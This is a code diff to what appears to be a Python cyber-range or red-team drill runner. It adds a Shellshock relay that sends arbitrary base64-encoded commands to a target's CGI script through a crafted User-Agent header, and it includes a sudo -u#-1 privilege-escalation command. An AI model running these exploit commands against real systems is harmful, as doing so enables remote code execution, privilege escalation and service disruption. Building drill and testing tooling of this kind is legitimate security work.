@@ -14,6 +14,7 @@
 from __future__ import annotations
 
 import re
+import base64
 import time
 from dataclasses import dataclass, field
 
@@ -31,6 +32,10 @@ PRIVESC_VECTORS = {
         'apply': "sudo -u#-1 id 2>/dev/null || sudo -u#-1 /usr/bin/id",
     },
 }
+
+# 目标执行通道注册表：exploit_id → 中继形态。仅 shellshock 具备通用 RCE 中继
+# （CGI 头注入可执行任意命令）。sqli 等 SQL 通道无 shell，不得声称为目标执行通道。
+RELAY_CHANNELS = {'csle-shellshock': 'ua-echo'}
 
 # 工件标记：模板/脚本中 echo __DRILL_ARTIFACT__:<path> 的行会被登记（§六-4）
 ARTIFACT_MARK = '__DRILL_ARTIFACT__:'
@@ -89,7 +94,11 @@ def _placeholders(step, context: dict) -> dict:
     """docx Step + 上下文 → 模板占位符集。params 键直接透传为占位符。"""
     values = dict(context.get('placeholders') or {})
     params = step.params if hasattr(step, 'params') else (step.get('params') if isinstance(step, dict) else {})
-    for key, value in (params or {}).items():
+    if params is None:
+        params = {}
+    if hasattr(params, 'model_dump'):            # pydantic 模型（受理模型直传）
+        params = params.model_dump()
+    for key, value in params.items():
         if isinstance(value, list):
             values[str(key)] = ' '.join(str(item) for item in value)
         else:
@@ -153,6 +162,26 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
 
     hook = entry.get('judge_hook')
 
+    # ── 目标通道分发：后利用动作必须跑在目标机（经前置利用建立的中继）──
+    orig_run = run_command
+    if name in ('PrivilegeEscalate', 'DegradeServices', 'Impact'):
+        channel = (context.get('target_channel') or {})
+        if not channel:
+            return finish(FAIL, -1, '', '目标无可用执行通道（前置 ExploitRemoteService 未建立 RCE 中继）')
+        relay = RELAY_CHANNELS.get(channel.get('exploit_id'))
+        if not relay:
+            return finish(FAIL, -1, '', "exploit %s 不提供目标执行通道" % channel.get('exploit_id'))
+        if relay == 'ua-echo':
+            _plain = run_command
+            def run_command(cmd, timeout=None):   # UA 头注入中继：base64 包裹免引号地狱
+                # mod_cgi 要求输出带头（500 坑，手册 §4.8）：先 echo 头 + 空行
+                encoded = base64.b64encode(cmd.encode()).decode()
+                return _plain("echo %s | base64 -d | bash" % encoded
+                              if False else
+                              "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; "
+                              "echo %s | base64 -d | bash' http://%s/cgi-bin/vulnerable"
+                              % (encoded, channel.get('target_ip', '')))
+
     # ── 特殊判据钩子 ──
     if hook == 'skip_if_root':
         rc, out = run_command('id')
@@ -189,18 +218,20 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
     if hook == 'deception_scan':
         base_cmd, missing = render(entry['command_template'], values)
         brc, bout = run_command(base_cmd)
+        import re as _re
         suspicious = [line for line in bout.splitlines()
-                      if line.strip() and not line.startswith('PORT')]
-        if not suspicious:
-            return finish(FAIL, brc, bout, '未发现诱饵/错配特征（环境欺骗维度为空）')
-        return finish(SUCCESS, brc, '\n'.join(suspicious), '')
+                      if _re.search(r'^\s*[0-9]{1,5}/tcp\s+open', line)
+                      and line.strip().split('/')[-1].split()[1:]]
+        if suspicious and not _re.search(r'massdns|Assertion', bout):
+            return finish(SUCCESS, brc, '\n'.join(suspicious), '')
+        return finish(FAIL, brc, bout, '未发现诱饵/错配特征（环境欺骗维度为空）')
 
     if hook == 'degrade_probe':
-        probe_cmd, _ = render('{probe_url}', values)
-        before_rc, before = run_command(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
+        probe_cmd, _ = render('http://{target_ip}:{port}', values)
+        before_rc, before = orig_run(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
         main_cmd, missing = render(entry['command_template'], values)
         mrc, mout = run_command(main_cmd)
-        after_rc, after = run_command(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
+        after_rc, after = orig_run(f'curl -s -o /dev/null -w "%{{http_code}}" -m 5 {probe_cmd}')
         degraded = (before.strip() == '200' and after.strip() != '200') or after_rc != 0
         out = f'before={before.strip()} after={after.strip()}\n{mout}'
         return finish(SUCCESS if degraded else FAIL, mrc, out,
@@ -210,7 +241,16 @@ def execute_step(step, entry: dict, context: dict, run_command, *,
     command, missing = render(entry['command_template'], values)
     rc, out = run_command(command, timeout=STEP_TIMEOUT)
     actual = SUCCESS if judge(out, entry.get('success_judge', '')) else FAIL
+    if actual == SUCCESS and name == 'ExploitRemoteService':
+        exploit_id = (values.get('exploit_id') or '').strip()
+        if exploit_id in RELAY_CHANNELS:
+            context['target_channel'] = {'exploit_id': exploit_id,
+                                         'target_ip': values.get('target_ip', '')}
     return finish(actual, rc, out, '' if actual == SUCCESS else '成功判据未满足')
+
+
+def _shquote(text):
+    return "'" + text.replace("'", "'" + chr(92) + "''") + "'"
 
 
 def execute_sequence(steps, entries, context, run_command, *, clock=time.monotonic):
@@ -234,6 +274,7 @@ def execute_sequence(steps, entries, context, run_command, *, clock=time.monoton
             continue
         result = execute_step(step, entry, context, run_command, clock=clock)
         results.append(result)
-        if result.actual != SUCCESS:
+        if result.actual == FAIL:
+            # 仅 FAIL 终止序列（SKIPPED 是合法的非失败产出，不级联——2026-11-30 口径）
             halted = result.seq
     return results
